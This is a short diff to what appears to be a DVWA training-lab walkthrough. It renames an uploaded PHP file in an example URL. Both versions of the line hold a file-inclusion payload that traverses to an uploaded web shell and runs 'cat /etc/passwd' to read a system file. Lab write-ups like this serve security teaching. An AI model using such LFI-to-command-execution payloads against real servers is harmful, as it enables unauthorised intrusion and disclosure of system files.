@@ -210,7 +210,7 @@ Now, under the File Inclusion tab, and also knowing the filepath, all we do is t
 
 
 ```
-http://host/DVWA-master/vulnerabilities/fi/?page=../../hackable/uploads/RCE_via_LFI.php?cmd=cat /etc/passwd
+http://host/DVWA-master/vulnerabilities/fi/?page=../../hackable/uploads/rce_test.php?cmd=cat /etc/passwd
 ```
 
 
